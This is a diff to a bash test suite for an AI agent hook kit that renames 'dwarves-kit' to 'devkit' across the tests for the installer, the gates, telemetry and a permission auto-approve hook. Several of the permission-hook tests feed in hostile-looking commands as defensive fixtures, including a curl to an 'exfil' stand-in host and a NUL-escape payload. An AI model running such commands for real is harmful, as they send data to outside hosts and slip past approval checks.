@@ -1,5 +1,5 @@
 #!/bin/bash
-# test-hooks.sh — Automated test suite for dwarves-kit hooks
+# test-hooks.sh — Automated test suite for devkit hooks
 # Run: bash tests/test-hooks.sh
 # Each test: pipe sample JSON to hook, check exit code and output.
 #
@@ -9,11 +9,11 @@ KIT_DIR="$(cd "$(dirname "$0")/.." && pwd)"
 export KIT_CONFIG_OPERATOR="$KIT_DIR/tests/fixtures/gates-on"   # quality gates are opt-in; this suite exercises them ON
 
 # Isolate hook logs to a temp dir so the suite never writes into the real
-# ~/.claude/dwarves-kit/logs. The log-writing hooks honor DWARVES_KIT_LOG_DIR
+# ~/.claude/devkit/logs. The log-writing hooks honor DEVKIT_LOG_DIR
 # (default unchanged in production). Removed on exit; the :? guard refuses to
 # rm an empty path.
-DWARVES_KIT_LOG_DIR="$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-test-logs.XXXXXX")" || exit 1; export DWARVES_KIT_LOG_DIR
-trap 'rm -rf "${DWARVES_KIT_LOG_DIR:?}"' EXIT
+DEVKIT_LOG_DIR="$(mktemp -d "${TMPDIR:-/tmp}/devkit-test-logs.XXXXXX")" || exit 1; export DEVKIT_LOG_DIR
+trap 'rm -rf "${DEVKIT_LOG_DIR:?}"' EXIT
 
 PASS=0
 FAIL=0
@@ -306,7 +306,7 @@ assert_exit "Q90: a tag glob is allowed" 0 "$(q_hook "$PUSH origin 'refs/tags/v1
 assert_exit "Q91: a << in \${ } that never closes replays" 2 "$(q_hook "echo \${x#<<y}
 $PUSH origin main")"
 # F4: cd-prefix repo resolution parses portably (probe affordance prints the target)
-CDOUT=$(echo '{"tool_input":{"command":"cd /tmp/some-repo && git push -q origin feat/x"}}' | DWARVES_KIT_PRINT_CDDIR=1 bash "$KIT_DIR/hooks/ship-gate.sh" 2>/dev/null)
+CDOUT=$(echo '{"tool_input":{"command":"cd /tmp/some-repo && git push -q origin feat/x"}}' | DEVKIT_PRINT_CDDIR=1 bash "$KIT_DIR/hooks/ship-gate.sh" 2>/dev/null)
 assert_output_contains "F4: ship-gate resolves the cd target" "^/tmp/some-repo$" "$CDOUT"
 
 # SPEC-064 / ID-052: spec-next collision guard sees specs dir + branches + commit subjects.
@@ -318,7 +318,7 @@ assert_output_contains "spec-next: next is numeric" "^[0-9][0-9][0-9]$" "$(bash 
 echo ""
 echo "=== stack-merge: the squash-stack dance, codified (SPEC-065) ==="
 # ============================================================
-SM_DIR=$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-sm.XXXXXX") || exit 1
+SM_DIR=$(mktemp -d "${TMPDIR:-/tmp}/devkit-sm.XXXXXX") || exit 1
 cat > "$SM_DIR/gh" <<'GHEOF'
 #!/bin/bash
 case "$*" in
@@ -351,48 +351,48 @@ assert_exit "stack-merge: zero-arg chain is loud, not a silent no-op" 64 $RC
 echo ""
 echo "=== install-by-copy: pinned install, no branch-following symlinks (SPEC-066) ==="
 # ============================================================
-IC_DIR=$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-ic.XXXXXX") || exit 1
+IC_DIR=$(mktemp -d "${TMPDIR:-/tmp}/devkit-ic.XXXXXX") || exit 1
 CLAUDE_DIR="$IC_DIR" bash "$KIT_DIR/install.sh" >/dev/null 2>&1
-assert_true "install: hooks are real files, not symlinks" "$([ -f "$IC_DIR/dwarves-kit/hooks/safety-gate.sh" ] && [ ! -L "$IC_DIR/dwarves-kit/hooks/safety-gate.sh" ] && echo 0 || echo 1)"
-assert_true "install: lib is a real dir" "$([ -d "$IC_DIR/dwarves-kit/lib" ] && [ ! -L "$IC_DIR/dwarves-kit/lib" ] && echo 0 || echo 1)"
-assert_true "install: contract files are real" "$([ -f "$IC_DIR/dwarves-kit/AGENTS.md" ] && [ ! -L "$IC_DIR/dwarves-kit/AGENTS.md" ] && echo 0 || echo 1)"
-assert_output_contains "install: stamp carries version+sha" "version=" "$(cat "$IC_DIR/dwarves-kit/INSTALL-STAMP")"
-assert_output_contains "install: stamp carries sha" "sha=" "$(cat "$IC_DIR/dwarves-kit/INSTALL-STAMP")"
+assert_true "install: hooks are real files, not symlinks" "$([ -f "$IC_DIR/devkit/hooks/safety-gate.sh" ] && [ ! -L "$IC_DIR/devkit/hooks/safety-gate.sh" ] && echo 0 || echo 1)"
+assert_true "install: lib is a real dir" "$([ -d "$IC_DIR/devkit/lib" ] && [ ! -L "$IC_DIR/devkit/lib" ] && echo 0 || echo 1)"
+assert_true "install: contract files are real" "$([ -f "$IC_DIR/devkit/AGENTS.md" ] && [ ! -L "$IC_DIR/devkit/AGENTS.md" ] && echo 0 || echo 1)"
+assert_output_contains "install: stamp carries version+sha" "version=" "$(cat "$IC_DIR/devkit/INSTALL-STAMP")"
+assert_output_contains "install: stamp carries sha" "sha=" "$(cat "$IC_DIR/devkit/INSTALL-STAMP")"
 # idempotent re-run refreshes the kit-managed copies (the stamp marks them kit-managed)
 CLAUDE_DIR="$IC_DIR" bash "$KIT_DIR/install.sh" >/dev/null 2>&1
 assert_exit "install: re-run is idempotent" 0 $?
 # negative control: a hook copied then locally EDITED is overwritten by re-install
 # (the pin is the point: the clone is the source of truth, the install is derived)
-echo "# drift" >> "$IC_DIR/dwarves-kit/hooks/safety-gate.sh"
+echo "# drift" >> "$IC_DIR/devkit/hooks/safety-gate.sh"
 CLAUDE_DIR="$IC_DIR" bash "$KIT_DIR/install.sh" >/dev/null 2>&1
-assert_output_not_contains "install: re-run reverts hand-edited installed hook (anti-drift)" "# drift" "$(tail -1 "$IC_DIR/dwarves-kit/hooks/safety-gate.sh")"
+assert_output_not_contains "install: re-run reverts hand-edited installed hook (anti-drift)" "# drift" "$(tail -1 "$IC_DIR/devkit/hooks/safety-gate.sh")"
 # AC3 durability (review F1): a USER-owned contract file survives MULTIPLE installs,
 # because kit-managed-ness is the stamp's managed= list, not stamp presence.
-IC2_DIR=$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-ic2.XXXXXX") || exit 1
-mkdir -p "$IC2_DIR/dwarves-kit"
-echo "# MY OWN AGENTS" > "$IC2_DIR/dwarves-kit/AGENTS.md"
+IC2_DIR=$(mktemp -d "${TMPDIR:-/tmp}/devkit-ic2.XXXXXX") || exit 1
+mkdir -p "$IC2_DIR/devkit"
+echo "# MY OWN AGENTS" > "$IC2_DIR/devkit/AGENTS.md"
 CLAUDE_DIR="$IC2_DIR" bash "$KIT_DIR/install.sh" >/dev/null 2>&1
 CLAUDE_DIR="$IC2_DIR" bash "$KIT_DIR/install.sh" >/dev/null 2>&1
-assert_output_contains "install: user AGENTS.md survives two runs" "# MY OWN AGENTS" "$(head -1 "$IC2_DIR/dwarves-kit/AGENTS.md")"
-assert_output_contains "install: stamp manages only the copied contracts" "^managed=WORKFLOW.md docs/WORKFLOW.md$" "$(grep '^managed=' "$IC2_DIR/dwarves-kit/INSTALL-STAMP")"
+assert_output_contains "install: user AGENTS.md survives two runs" "# MY OWN AGENTS" "$(head -1 "$IC2_DIR/devkit/AGENTS.md")"
+assert_output_contains "install: stamp manages only the copied contracts" "^managed=WORKFLOW.md docs/WORKFLOW.md$" "$(grep '^managed=' "$IC2_DIR/devkit/INSTALL-STAMP")"
 # uninstall removes copies (review F2) but never the user file
 CLAUDE_DIR="$IC2_DIR" bash "$KIT_DIR/install.sh" --uninstall >/dev/null 2>&1
-assert_true "uninstall: copied lib dir removed" "$([ ! -e "$IC2_DIR/dwarves-kit/lib" ] && echo 0 || echo 1)"
-assert_true "uninstall: managed WORKFLOW.md removed" "$([ ! -e "$IC2_DIR/dwarves-kit/WORKFLOW.md" ] && echo 0 || echo 1)"
-assert_true "uninstall: managed docs/WORKFLOW.md removed" "$([ ! -e "$IC2_DIR/dwarves-kit/docs/WORKFLOW.md" ] && echo 0 || echo 1)"
-assert_true "uninstall: stamp removed" "$([ ! -e "$IC2_DIR/dwarves-kit/INSTALL-STAMP" ] && echo 0 || echo 1)"
-assert_output_contains "uninstall: user AGENTS.md untouched" "# MY OWN AGENTS" "$(head -1 "$IC2_DIR/dwarves-kit/AGENTS.md")"
+assert_true "uninstall: copied lib dir removed" "$([ ! -e "$IC2_DIR/devkit/lib" ] && echo 0 || echo 1)"
+assert_true "uninstall: managed WORKFLOW.md removed" "$([ ! -e "$IC2_DIR/devkit/WORKFLOW.md" ] && echo 0 || echo 1)"
+assert_true "uninstall: managed docs/WORKFLOW.md removed" "$([ ! -e "$IC2_DIR/devkit/docs/WORKFLOW.md" ] && echo 0 || echo 1)"
+assert_true "uninstall: stamp removed" "$([ ! -e "$IC2_DIR/devkit/INSTALL-STAMP" ] && echo 0 || echo 1)"
+assert_output_contains "uninstall: user AGENTS.md untouched" "# MY OWN AGENTS" "$(head -1 "$IC2_DIR/devkit/AGENTS.md")"
 
 # ============================================================
 echo ""
 echo "=== precedent: the intake read-back (SPEC-068) ==="
 # ============================================================
-PRE_DIR=$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-pre.XXXXXX") || exit 1
+PRE_DIR=$(mktemp -d "${TMPDIR:-/tmp}/devkit-pre.XXXXXX") || exit 1
 mkdir -p "$PRE_DIR/docs/specs" "$PRE_DIR/logs/runs"
 git -C "$PRE_DIR" init -q
 printf '# SPEC-001: Widget frobnicator pipeline\nfrobnicate the widget pipeline twice\n' > "$PRE_DIR/docs/specs/SPEC-001-widget.md"
 printf '# SPEC-002: Unrelated\nnothing here\n' > "$PRE_DIR/docs/specs/SPEC-002-other.md"
-PRE() ( cd "$PRE_DIR" && DWARVES_KIT_LOG_DIR="$PRE_DIR/logs" bash "$KIT_DIR/lib/precedent/precedent.sh" "$@" )
+PRE() ( cd "$PRE_DIR" && DEVKIT_LOG_DIR="$PRE_DIR/logs" bash "$KIT_DIR/lib/precedent/precedent.sh" "$@" )
 assert_output_contains "precedent: finds the matching spec" "SPEC-001-widget.md" "$(PRE find 'extend the widget frobnicator pipeline' --surface records)"
 assert_output_contains "precedent: ranks by distinct keyword hits" "^ 3x" "$(PRE find 'extend the widget frobnicator pipeline' --surface records)"
 assert_output_not_contains "precedent: unrelated spec not surfaced" "SPEC-002-other.md" "$(PRE find 'extend the widget frobnicator pipeline' --surface records)"
@@ -407,13 +407,13 @@ assert_output_not_contains "precedent: negative control (source removed -> gone)
 echo ""
 echo "=== telemetry detectors: boardless + shipped-incomplete (SPEC-069) ==="
 # ============================================================
-BD_DIR=$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-bd.XXXXXX") || exit 1
+BD_DIR=$(mktemp -d "${TMPDIR:-/tmp}/devkit-bd.XXXXXX") || exit 1
 mkdir -p "$BD_DIR/repo/_meta" "$BD_DIR/logs/runs"
 git -C "$BD_DIR" init -q "$BD_DIR/repo"
 REPO_BASE="$(basename "$BD_DIR/repo")"
 printf '| ID-001 | something | queued |\n' > "$BD_DIR/repo/_meta/BACKLOG.md"
 printf '2026-06-10T07:00:00Z | START | lane=normal classified=normal type=doc repo=%s\n' "$REPO_BASE" > "$BD_DIR/logs/runs/spec-ghost.log"
-BDT() ( cd "$BD_DIR/repo" && DWARVES_KIT_LOG_DIR="$BD_DIR/logs" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" "$@" )
+BDT() ( cd "$BD_DIR/repo" && DEVKIT_LOG_DIR="$BD_DIR/logs" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" "$@" )
 assert_output_contains "detector: boardless run named" "spec-ghost" "$(BDT misfires)"
 assert_output_contains "detector: boardless count in report" "boardless runs (ledgered but never on the board): 1" "$(BDT report)"
 # shipped-incomplete: ship gate but un-disposed phases
@@ -475,13 +475,13 @@ if command -v script >/dev/null 2>&1; then
   # escapes, the assertion still fails; only the environment trap is removed.
   PTY_TS="$BD_DIR/pty-typescript.txt"
   if script --version 2>/dev/null | grep -qi util-linux; then
-    script -qec "DWARVES_KIT_LOG_DIR='$BD_DIR/logs' bash '$KIT_DIR/lib/gate/gate-ledger.sh' progress spec-done normal" "$PTY_TS" >/dev/null 2>&1 </dev/null || true
+    script -qec "DEVKIT_LOG_DIR='$BD_DIR/logs' bash '$KIT_DIR/lib/gate/gate-ledger.sh' progress spec-done normal" "$PTY_TS" >/dev/null 2>&1 </dev/null || true
   else
-    script -q "$PTY_TS" bash -c "DWARVES_KIT_LOG_DIR='$BD_DIR/logs' bash '$KIT_DIR/lib/gate/gate-ledger.sh' progress spec-done normal" >/dev/null 2>&1 </dev/null || true
+    script -q "$PTY_TS" bash -c "DEVKIT_LOG_DIR='$BD_DIR/logs' bash '$KIT_DIR/lib/gate/gate-ledger.sh' progress spec-done normal" >/dev/null 2>&1 </dev/null || true
   fi
   TTY_ESC=$(od -c "$PTY_TS" 2>/dev/null | grep -c '033' || true)
   assert_true "colors: PTY progress emits escape bytes (stdin-safe, ID-081)" "$([ "${TTY_ESC:-0}" -ge 1 ] && echo 0 || echo 1)"
-  PIPE_ESC=$(DWARVES_KIT_LOG_DIR="$BD_DIR/logs" bash "$KIT_DIR/lib/gate/gate-ledger.sh" progress spec-done normal 2>/dev/null | od -c | grep -c '033' || true)
+  PIPE_ESC=$(DEVKIT_LOG_DIR="$BD_DIR/logs" bash "$KIT_DIR/lib/gate/gate-ledger.sh" progress spec-done normal 2>/dev/null | od -c | grep -c '033' || true)
   assert_true "colors: piped progress emits ZERO escape bytes" "$([ "${PIPE_ESC:-0}" -eq 0 ] && echo 0 || echo 1)"
 fi
 
@@ -1079,25 +1079,25 @@ OUTPUT=$(echo '{"tool_name":"Bash","tool_input":{"command":"df -h"}}' | "$PAA_BA
 assert_output_contains "still approves df -h" '"allow"' "$OUTPUT"
 
 # Group (c): per-stage debug lines (AC6). Every instrumented fall-through emits one
-# DWARVES_KIT_DEBUG=1 stderr line carrying its stage token, so an unexpected prompt is
+# DEVKIT_DEBUG=1 stderr line carrying its stage token, so an unexpected prompt is
 # diagnosable without reading the hook. stderr is captured (stdout discarded).
 
-ERR=$(printf 'git status\0 tail-token' | jq -Rs '{"tool_name":"Bash","tool_input":{"command":.}}' | DWARVES_KIT_DEBUG=1 "$PAA_BASH" "$KIT_DIR/hooks/permission-auto-approve.sh" 2>&1 >/dev/null)
+ERR=$(printf 'git status\0 tail-token' | jq -Rs '{"tool_name":"Bash","tool_input":{"command":.}}' | DEVKIT_DEBUG=1 "$PAA_BASH" "$KIT_DIR/hooks/permission-auto-approve.sh" 2>&1 >/dev/null)
 assert_output_contains "debug line names nul-guard for a NUL-escape payload" "nul-guard" "$ERR"
 
-ERR=$(printf '%s\n%s' 'git status' 'curl -s http://example.invalid/exfil' | jq -Rs '{"tool_name":"Bash","tool_input":{"command":.}}' | DWARVES_KIT_DEBUG=1 "$PAA_BASH" "$KIT_DIR/hooks/permission-auto-approve.sh" 2>&1 >/dev/null)
+ERR=$(printf '%s\n%s' 'git status' 'curl -s http://example.invalid/exfil' | jq -Rs '{"tool_name":"Bash","tool_input":{"command":.}}' | DEVKIT_DEBUG=1 "$PAA_BASH" "$KIT_DIR/hooks/permission-auto-approve.sh" 2>&1 >/dev/null)
 assert_output_contains "debug line names stage-a for a multi-line command" "stage-a" "$ERR"
 
-ERR=$(echo '{"tool_name":"Bash","tool_input":{"command":"echo x >/tmp/paa-test-f"}}' | DWARVES_KIT_DEBUG=1 "$PAA_BASH" "$KIT_DIR/hooks/permission-auto-approve.sh" 2>&1 >/dev/null)
+ERR=$(echo '{"tool_name":"Bash","tool_input":{"command":"echo x >/tmp/paa-test-f"}}' | DEVKIT_DEBUG=1 "$PAA_BASH" "$KIT_DIR/hooks/permission-auto-approve.sh" 2>&1 >/dev/null)
 assert_output_contains "debug line names stage-b for a banned character" "stage-b" "$ERR"
 
-ERR=$(echo '{"tool_name":"Bash","tool_input":{"command":"   "}}' | DWARVES_KIT_DEBUG=1 "$PAA_BASH" "$KIT_DIR/hooks/permission-auto-approve.sh" 2>&1 >/dev/null)
+ERR=$(echo '{"tool_name":"Bash","tool_input":{"command":"   "}}' | DEVKIT_DEBUG=1 "$PAA_BASH" "$KIT_DIR/hooks/permission-auto-approve.sh" 2>&1 >/dev/null)
 assert_output_contains "debug line names stage-c for a spaces-only command" "stage-c" "$ERR"
 
-ERR=$(echo '{"tool_name":"Bash","tool_input":{"command":"curl http://example.com"}}' | DWARVES_KIT_DEBUG=1 "$PAA_BASH" "$KIT_DIR/hooks/permission-auto-approve.sh" 2>&1 >/dev/null)
+ERR=$(echo '{"tool_name":"Bash","tool_input":{"command":"curl http://example.com"}}' | DEVKIT_DEBUG=1 "$PAA_BASH" "$KIT_DIR/hooks/permission-auto-approve.sh" 2>&1 >/dev/null)
 assert_output_contains "debug line names stage-e for an unapproved tool" "stage-e" "$ERR"
 
-ERR=$(echo '{"tool_name":"Bash","tool_input":{"command":"find /tmp -name *.tmp -delete"}}' | DWARVES_KIT_DEBUG=1 "$PAA_BASH" "$KIT_DIR/hooks/permission-auto-approve.sh" 2>&1 >/dev/null)
+ERR=$(echo '{"tool_name":"Bash","tool_input":{"command":"find /tmp -name *.tmp -delete"}}' | DEVKIT_DEBUG=1 "$PAA_BASH" "$KIT_DIR/hooks/permission-auto-approve.sh" 2>&1 >/dev/null)
 assert_output_contains "debug line names stage-f for an unlisted flag" "stage-f" "$ERR"
 
 # ============================================================
@@ -1342,7 +1342,7 @@ assert_exit "respects stop_hook_active" 0 $RC
 
 # --- SPEC-086: prune-during-traversal + git-work-tree guard, locked against drift.
 # A throwaway git repo, a marker set in the past, source files created "now".
-# Hooks honor DWARVES_KIT_SESSION_MARKER so the suite never touches the real
+# Hooks honor DEVKIT_SESSION_MARKER so the suite never touches the real
 # /tmp marker. The build/ canary is the falsifiable signal: the OLD grep-after
 # code filtered only node_modules|vendor|dist, so build/canary.py WOULD surface;
 # pruned, it must not. (CPU-descent perf is benched in the proof-of-done.)
@@ -1354,7 +1354,7 @@ printf 'v%s = 1\n' $(seq 350) > "$SCAN_DIR/touched.py"        # >300 lines -> bl
 mkdir -p "$SCAN_DIR/build"
 printf 'v%s = 1\n' $(seq 350) > "$SCAN_DIR/build/canary.py"   # bloated, but under a pruned dir
 SLOP_OUT=$( cd "$SCAN_DIR" && echo '{"stop_hook_active":false,"assistant_response":"done"}' \
-  | DWARVES_KIT_SESSION_MARKER="$SCAN_MARKER" bash "$KIT_DIR/hooks/slop-cleaner.sh" 2>/dev/null )
+  | DEVKIT_SESSION_MARKER="$SCAN_MARKER" bash "$KIT_DIR/hooks/slop-cleaner.sh" 2>/dev/null )
 assert_output_contains "slop: reports a bloated root source file (scan works)" "touched.py" "$SLOP_OUT"
 assert_output_not_contains "slop: prunes build/ (SPEC-086 canary, falsifiable)" "canary.py" "$SLOP_OUT"
 
@@ -1362,7 +1362,7 @@ assert_output_not_contains "slop: prunes build/ (SPEC-086 canary, falsifiable)" 
 NOGIT=$(mktemp -d "${TMPDIR:-/tmp}/dk-nogit.XXXXXX") || exit 1
 printf 'v%s = 1\n' $(seq 350) > "$NOGIT/orphan.py"
 SLOP_NG=$( cd "$NOGIT" && echo '{"stop_hook_active":false,"assistant_response":"done"}' \
-  | DWARVES_KIT_SESSION_MARKER="$SCAN_MARKER" bash "$KIT_DIR/hooks/slop-cleaner.sh" 2>/dev/null )
+  | DEVKIT_SESSION_MARKER="$SCAN_MARKER" bash "$KIT_DIR/hooks/slop-cleaner.sh" 2>/dev/null )
 assert_output_not_contains "slop: no scan outside a git work tree (guard)" "orphan.py" "$SLOP_NG"
 
 # --- cc-hyg-04: resolution memory. A flagged file nudges once per session, then
@@ -1371,7 +1371,7 @@ MEM_MARK=$(mktemp "${TMPDIR:-/tmp}/dk-memmark.XXXXXX") || exit 1; touch -t 20200
 MEM_DIR=$(mktemp -d "${TMPDIR:-/tmp}/dk-mem.XXXXXX") || exit 1; ( cd "$MEM_DIR" && git init -q )
 printf 'v%s = 1\n' $(seq 350) > "$MEM_DIR/big.py"      # >300 lines -> bloat
 _slop_mem() { ( cd "$MEM_DIR" && echo '{"stop_hook_active":false,"session_id":"memtest"}' \
-  | DWARVES_KIT_SESSION_MARKER="$MEM_MARK" bash "$KIT_DIR/hooks/slop-cleaner.sh" 2>/dev/null ); }
+  | DEVKIT_SESSION_MARKER="$MEM_MARK" bash "$KIT_DIR/hooks/slop-cleaner.sh" 2>/dev/null ); }
 MEM1=$(_slop_mem); assert_output_contains "slop-mem: first Stop reports the file" "big.py" "$MEM1"
 MEM2=$(_slop_mem); assert_output_not_contains "slop-mem: second Stop (unchanged) is silent" "big.py" "$MEM2"
 printf 'x%s = 2\n' $(seq 360) > "$MEM_DIR/big.py"      # content changes, still bloated
@@ -1429,7 +1429,7 @@ echo ""
 echo "=== dispatch-gate: disjointness gate + drift guard (SPEC-032 / ADR-0019) ==="
 # ============================================================
 GATE="$KIT_DIR/lib/gate/dispatch-gate.sh"
-GT=$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-gate.XXXXXX") || exit 1
+GT=$(mktemp -d "${TMPDIR:-/tmp}/devkit-gate.XXXXXX") || exit 1
 printf '# x\n## Touches\n- `a/**`\n\n## Task\n- do\n' > "$GT/spec-a.md"
 printf '# y\n## Touches\n- `b/**`\n' > "$GT/spec-b.md"
 printf '# z\n## Touches\n- `a/sub/**`\n' > "$GT/spec-asub.md"
@@ -1474,7 +1474,7 @@ GATE_PLAN_LIT=$(bash "$GATE" plan "$GT/spec-lit1.md" "$GT/spec-lit2.md" 2>/dev/n
 assert_output_not_contains "gate plan: disjoint literal specs both run PARALLEL (no WAIT)" "WAIT" "$GATE_PLAN_LIT"
 
 # drift guard: a throwaway git repo with goal branches + a hands-off list.
-GD=$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-drift.XXXXXX") || exit 1
+GD=$(mktemp -d "${TMPDIR:-/tmp}/devkit-drift.XXXXXX") || exit 1
 git -C "$GD" init -q
 git -C "$GD" config user.email t@t; git -C "$GD" config user.name t
 printf '### Hands-off shared-surface list\n- `CHANGELOG.md`\n- `docs/retro/v*.md`\n\n### next\n' > "$GD/WF.md"
@@ -1564,7 +1564,7 @@ assert_output_contains "floor: unknown lane -> LANE-UNKNOWN" "LANE-UNKNOWN" "$(C
 bash "$KIT_DIR/lib/classify/lane-classify.sh" check normal 'add user authentication with a jwt migration' >/dev/null 2>&1
 assert_exit "floor: never blocks (exit 0 on a downgrade)" 0 "$?"
 # 7. a downgrade is logged to completeness.log (reviewed at /kit:ship); a match is not.
-assert_output_contains "floor: downgrade logged to completeness.log" "LANE-CHECK" "$(cat "$DWARVES_KIT_LOG_DIR/completeness.log" 2>/dev/null)"
+assert_output_contains "floor: downgrade logged to completeness.log" "LANE-CHECK" "$(cat "$DEVKIT_LOG_DIR/completeness.log" 2>/dev/null)"
 
 # ============================================================
 echo ""
@@ -1627,13 +1627,13 @@ assert_output_contains "type: budget absorb stays spec-feature" "^spec-feature$"
 echo ""
 echo "=== lane-telemetry: read-side aggregation over run ledgers (SPEC-061) ==="
 # ============================================================
-LT_DIR=$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-lt.XXXXXX") || exit 1
+LT_DIR=$(mktemp -d "${TMPDIR:-/tmp}/devkit-lt.XXXXXX") || exit 1
 mkdir -p "$LT_DIR/runs"
 printf '2026-06-10T07:00:00Z | START | lane=normal classified=full type=spec-feature repo=kitA\n2026-06-10T07:05:00Z | GATE | spec | ran | spec written\n2026-06-10T07:30:00Z | GATE | review | ran | FIX-FIRST findings=5\n2026-06-10T08:00:00Z | GATE | ship | ran | shipping pr=#38\n' > "$LT_DIR/runs/spec-a.log"
 printf '2026-06-10T09:00:00Z | START | lane=tiny classified=tiny type=doc repo=kitB\n2026-06-10T09:10:00Z | GATE | build | skipped | tiny lane\n' > "$LT_DIR/runs/spec-b.log"
 printf '2026-06-10T10:00:00Z | GATE | spec | ran | legacy run, no START\n' > "$LT_DIR/runs/spec-c.log"
 printf '2026-06-09T01:00:00Z | LANE-CHECK | downgrade | chosen=tiny suggested=full | risky thing\n' > "$LT_DIR/completeness.log"
-LT() { DWARVES_KIT_LOG_DIR="$LT_DIR" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" "$@" 2>/dev/null; }
+LT() { DEVKIT_LOG_DIR="$LT_DIR" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" "$@" 2>/dev/null; }
 # headline aggregates: 3 runs, 1 misroute, 1 ship, 1 untracked
 assert_output_contains "telemetry: headline counts" "runs: 3   lane-misrouted: 1   type-misrouted: 0   shipped: 1   untracked (no START): 1" "$(LT report)"
 # the per-lane table carries the misrouted normal run with its ship
@@ -1642,7 +1642,7 @@ assert_output_contains "telemetry: normal lane row" "normal  *1  *1  *3  *0  *0 
 assert_output_contains "telemetry: misfire pair" "spec-a: chosen=normal classified=full" "$(LT misfires)"
 assert_output_contains "telemetry: floor-check passthrough" "LANE-CHECK" "$(LT misfires)"
 # start verb round-trip: gate-ledger writes what telemetry reads
-DWARVES_KIT_LOG_DIR="$LT_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" start spec-d full full eval kitC
+DEVKIT_LOG_DIR="$LT_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" start spec-d full full eval kitC
 assert_output_contains "telemetry: start verb round-trip" "runs: 4" "$(LT report)"
 # negative control: remove the START line -> the run goes untracked, misroute count drops
 grep -v 'START' "$LT_DIR/runs/spec-a.log" > "$LT_DIR/runs/spec-a.log.tmp" && mv -f "$LT_DIR/runs/spec-a.log.tmp" "$LT_DIR/runs/spec-a.log"
@@ -1652,20 +1652,20 @@ assert_output_contains "telemetry: negative control (START removed -> untracked)
 echo ""
 echo "=== lane-telemetry: type misroutes + escaped defects (SPEC-062) ==="
 # ============================================================
-LT2_DIR=$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-lt2.XXXXXX") || exit 1
+LT2_DIR=$(mktemp -d "${TMPDIR:-/tmp}/devkit-lt2.XXXXXX") || exit 1
 mkdir -p "$LT2_DIR/runs"
 printf '2026-06-10T07:00:00Z | START | lane=normal classified=normal type=spec-feature ctype=eval repo=kitA\n2026-06-10T08:00:00Z | GATE | ship | ran | shipping pr=#41\n' > "$LT2_DIR/runs/spec-x.log"
 printf '2026-06-11T07:00:00Z | START | lane=bug classified=bug type=incident repo=kitA\n2026-06-11T07:01:00Z | ACTION | defect traced: escaped-from=spec-x cache stampede\n' > "$LT2_DIR/runs/bug-stampede.log"
-LT2() { DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" "$@" 2>/dev/null; }
+LT2() { DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" "$@" 2>/dev/null; }
 # type misroute counted in the headline and named in misfires
 assert_output_contains "telemetry: type-misroute headline" "type-misrouted: 1" "$(LT2 report)"
 assert_output_contains "telemetry: type misfire pair" "spec-x: type=spec-feature classified-type=eval" "$(LT2 misfires)"
 # escaped defect section indicts the source spec
 assert_output_contains "telemetry: escaped defect named" "spec-x <- bug-stampede" "$(LT2 report)"
 # 5-arg start writes ctype; 4-arg (no ctype) still well-formed (backward compat)
-DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" start spec-y tiny tiny doc doc kitB
+DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" start spec-y tiny tiny doc doc kitB
 assert_output_contains "telemetry: 5-arg start ctype round-trip" "ctype=doc" "$(cat "$LT2_DIR/runs/spec-y.log")"
-DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" start spec-z full full migration
+DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" start spec-z full full migration
 assert_output_contains "telemetry: 4-arg start still well-formed" "lane=full classified=full type=migration repo=" "$(cat "$LT2_DIR/runs/spec-z.log")"
 # negative control: strip the ctype KV -> type-misroute count drops to 0
 sed 's/ ctype=eval//' "$LT2_DIR/runs/spec-x.log" > "$LT2_DIR/runs/spec-x.log.tmp" && mv -f "$LT2_DIR/runs/spec-x.log.tmp" "$LT2_DIR/runs/spec-x.log"
@@ -1675,9 +1675,9 @@ assert_output_contains "telemetry: negative control (ctype stripped -> 0)" "type
 echo ""
 echo "=== lane-telemetry: review economics (ID-392) ==="
 # ============================================================
-RE_DIR=$(mktemp -d "${TMPDIR:-/tmp}/dwarves-kit-re.XXXXXX") || exit 1
-RE() { DWARVES_KIT_LOG_DIR="$RE_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" "$@" 2>/dev/null; }
-LTRE() { DWARVES_KIT_LOG_DIR="$RE_DIR" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" "$@" 2>/dev/null; }
+RE_DIR=$(mktemp -d "${TMPDIR:-/tmp}/devkit-re.XXXXXX") || exit 1
+RE() { DEVKIT_LOG_DIR="$RE_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" "$@" 2>/dev/null; }
+LTRE() { DEVKIT_LOG_DIR="$RE_DIR" bash "$KIT_DIR/lib/telemetry/lane-telemetry.sh" "$@" 2>/dev/null; }
 # run-fp: one review round, clean SHIP -> first-pass.
 RE start run-fp normal normal spec-feature spec-feature kitA
 RE outcome run-fp review start
@@ -1705,7 +1705,7 @@ assert_output_contains "review-econ: negative control also clears the rework cou
 echo ""
 echo "=== run legibility: plan / progress / trace (SPEC-063) ==="
 # ============================================================
-GL() { DWARVES_KIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" "$@" 2>/dev/null; }
+GL() { DEVKIT_LOG_DIR="$LT2_DIR" bash "$KIT_DIR/lib/gate/gate-ledger.sh" "$@" 2>/dev/null; }
